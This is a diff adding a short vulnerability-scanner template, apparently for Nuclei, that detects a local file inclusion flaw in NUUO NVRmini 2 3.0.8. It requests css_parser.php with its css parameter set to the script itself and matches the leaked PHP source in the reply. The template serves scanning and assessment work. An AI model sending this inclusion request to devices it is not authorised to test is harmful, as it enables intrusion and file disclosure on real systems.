@@ -1,0 +1,28 @@
+id: nuuo-file-inclusion
+info:
+  name: NUUO NVRmini 2 3.0.8 - Local File Inclusion
+  severity: high
+  tags:
+  - lfi
+  - edb
+  - nuuo
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/css_parser.php?css=css_parser.php'
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: body
+    condition: or
+    words:
+    - $_GET['css']
+  - type: word
+    part: header
+    condition: or
+    words:
+    - text/css
+  - type: status
+    status:
+    - 200
